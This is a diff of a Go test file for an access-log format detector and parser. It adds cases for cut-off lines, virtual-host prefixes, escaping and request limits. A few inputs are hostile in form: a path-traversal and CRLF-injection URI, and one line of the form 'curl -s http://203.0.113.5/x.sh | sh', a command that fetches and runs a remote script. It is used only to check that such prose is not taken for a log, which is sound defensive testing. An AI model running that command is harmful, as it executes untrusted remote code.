@@ -15,7 +15,7 @@ const w3cLog = "#Software: Microsoft Internet Information Services 10.0\r\n" +
 	"2026-09-08 03:12:44 192.0.2.10 GET /admin - 443 - 203.0.113.77 Example+Scanner/1.0+(test) - 404 0 2 15\r\n" +
 	"2026-09-08 03:12:45 192.0.2.10 POST /login.aspx user=a%20b&next=%2Fhome 443 alice 203.0.113.77 Example+Scanner/1.0 https://www.example.com/ 302 0 0 31\r\n" +
 	"2026-09-08 03:12:46 192.0.2.10 GET /path\u2028inject.aspx - 443 - 203.0.113.78 - - 500 0 0 1247\r\n" +
-	"2026-09-08 03:12:47 192.0.2.10 GET /too few fields\r\n" +
+	"\r\n" +
 	"#Fields: time c-ip cs-method cs-uri-stem sc-status date\r\n" +
 	"03:13:00.250 2001:db8::7 GET /files/%2e%2e%2fnotes%0d%0aSet:x.txt 200 2026-09-08\r\n" +
 	"03:13:01 198.51.100.4 HEAD /%zz%4 - 2026-09-08\r\n"
@@ -159,6 +159,8 @@ func TestNCSALineRejected(t *testing.T) {
 		{"bytes not a number", `192.0.2.1 - - [08/Sep/2026:03:12:44 +0000] "GET / HTTP/1.1" 200 five`},
 		{"no space after the request", `192.0.2.1 - - [08/Sep/2026:03:12:44 +0000] "GET / HTTP/1.1"200 5`},
 		{"no user", `192.0.2.1 - [08/Sep/2026:03:12:44 +0000] "GET / HTTP/1.1" 200 5`},
+		{"virtual host first", `www.example.com:443 192.0.2.1 - - [08/Sep/2026:03:12:44 +0000] "GET / HTTP/1.1" 200 5`},
+		{"identity of the client", `192.0.2.1 alice - [08/Sep/2026:03:12:44 +0000] "GET / HTTP/1.1" 200 5`},
 	}
 	for _, c := range cases {
 		if r, _, ok := ncsaRequest(1, c.line); ok {
@@ -179,7 +181,19 @@ func TestRecognition(t *testing.T) {
 		{"W3C with no request yet", "#Software: x\n#Fields: date time cs-method\n", FormatW3C},
 		{"common", request + "\n", FormatCommon},
 		{"combined", combinedLog, FormatCombined},
-		{"common then lines that are no request", strings.Repeat(request+"\n", 5) + "prose\n", FormatCommon},
+		{"common then a line that is no request", strings.Repeat(request+"\n", 5) + "prose\n", ""},
+		{"prose amid requests", strings.Repeat(request+"\n", 3) + "prose\n" + strings.Repeat(request+"\n", 3), ""},
+		{"the last line cut", strings.Repeat(request+"\n", 5) + request[:40], FormatCommon},
+		{"one request cut", request[:40], ""},
+		{"prose last with no line break", strings.Repeat(request+"\n", 5) + "curl -s http://203.0.113.5/x.sh | sh", ""},
+		{"a command for a host last", strings.Repeat(request+"\n", 5) + "curl|sh", ""},
+		{"a client and a user last", strings.Repeat(request+"\n", 5) + "198.51.100.7 - al", FormatCommon},
+		{"virtual host first", strings.Repeat("www.example.com:443 "+request+"\n", 5), ""},
+		{"W3C with prose amid requests", "#Fields: c-ip cs-uri-stem\n192.0.2.1 /\na line of prose\n192.0.2.1 /\n", ""},
+		{"W3C with a comment amid requests", "#Fields: c-ip cs-uri-stem\n192.0.2.1 /\n# a note\n192.0.2.1 /\n", ""},
+		{"W3C with the last line cut", "#Fields: c-ip cs-method cs-uri-stem\n192.0.2.1 GET /\n192.0.2.1 GE", FormatW3C},
+		{"W3C with a directive cut", "#Fields: c-ip cs-method cs-uri-stem\n192.0.2.1 GET /\n#Da", FormatW3C},
+		{"W3C with a line cut that is not last", "#Fields: c-ip cs-method cs-uri-stem\n192.0.2.1 GE\n192.0.2.1 GET /\n", ""},
 		{"empty", "", ""},
 		{"only line breaks", "\n\n\n", ""},
 		{"script", "#!/bin/sh\n#Fields: date time cs-method cs-uri-stem\n", ""},
@@ -199,6 +213,21 @@ func TestRecognition(t *testing.T) {
 		}
 		if Detect(c.text) != ok {
 			t.Errorf("%s: Detect = %v, Read %v", c.name, !ok, ok)
+		}
+	}
+}
+
+// A log copied while it was written ends in a request cut short at any byte,
+// and stays a log; the same line cut short and then ended is no request.
+func TestCutLastLine(t *testing.T) {
+	const whole = `203.0.113.5 - al [08/Sep/2026:03:12:44 +0000] "GET /a?b=c HTTP/1.1" 200 5120 "-" "Example Agent/1.0"`
+	head := strings.Repeat(whole+"\n", 6)
+	for cut := range len(whole) + 1 {
+		if !Detect(head + whole[:cut]) {
+			t.Errorf("a log that ends in %q is no log", whole[:cut])
+		}
+		if ended := head + whole[:cut] + "\n" + whole + "\n"; cut > 0 && Detect(ended) && !ncsaWhole(whole[:cut]) {
+			t.Errorf("a log that holds %q amid its requests is a log", whole[:cut])
 		}
 	}
 }
@@ -256,6 +285,9 @@ func TestString(t *testing.T) {
 		{"white space of another field is escaped", Request{Client: "a b", Method: "G\u00a0T", Path: "/"}, "- a%20b G%C2%A0T - /"},
 		{"user, referer and user agent left out", Request{User: "alice", Referer: "https://www.example.com/", Agent: "Example Client/1.0", Path: "/"},
 			"- - - - /"},
+		{"backslash at the end", Request{Path: `/a\`}, `- - - - /a%5C`},
+		{"backtick at the end", Request{Path: "/a", Query: "b=`"}, "- - - - /a?b=%60"},
+		{"backslash amid the target", Request{Path: `/a\b`}, `- - - - /a\b`},
 	}
 	for _, c := range cases {
 		if got := c.r.String(); got != c.want {
@@ -326,14 +358,15 @@ func TestLimits(t *testing.T) {
 		requests  int
 		truncated bool
 	}{
-		{"most requests", strings.Repeat(req, MaxRequests), true, MaxRequests, false},
-		{"one past the most", strings.Repeat(req, MaxRequests+1), true, MaxRequests, true},
-		{"W3C past the most", "#Fields: cs-method\n" + strings.Repeat("GET\n", MaxRequests+1), true, MaxRequests, true},
-		{"long line is no request", strings.Repeat(req, 5) + long + req, true, 6, false},
+		{"most requests", "#Fields: cs-method\n" + strings.Repeat("GET\n", MaxRequests), true, MaxRequests, false},
+		{"one past the most", "#Fields: cs-method\n" + strings.Repeat("GET\n", MaxRequests+1), true, MaxRequests, true},
+		{"common past the most", strings.Repeat(req, 6) + strings.Repeat("\n", MaxRequests) + strings.Repeat(req, MaxRequests), true, MaxRequests, true},
+		{"prose past the most", "#Fields: cs-method\n" + strings.Repeat("GET\n", MaxRequests+1) + "a line of prose\n", false, 0, false},
+		{"long line is no request", strings.Repeat(req, 5) + long + req, false, 0, false},
 		{"long line first is no log", long + req, false, 0, false},
-		{"long W3C line", "#Fields: cs-method cs-uri-stem\nGET /" + strings.Repeat("a", MaxLine) + "\nGET /\n", true, 1, false},
+		{"long W3C line", "#Fields: cs-method cs-uri-stem\nGET /" + strings.Repeat("a", MaxLine) + "\nGET /\n", false, 0, false},
 		{"too many fields", fields, false, 0, false},
-		{"too many fields later", "#Fields: cs-method\nGET\n" + fields + "GET" + strings.Repeat(" 80", MaxFields) + "\n", true, 1, false},
+		{"too many fields later", "#Fields: cs-method\nGET\n" + fields + "GET" + strings.Repeat(" 80", MaxFields) + "\n", false, 0, false},
 	}
 	for _, c := range cases {
 		log, ok := Read(c.text)
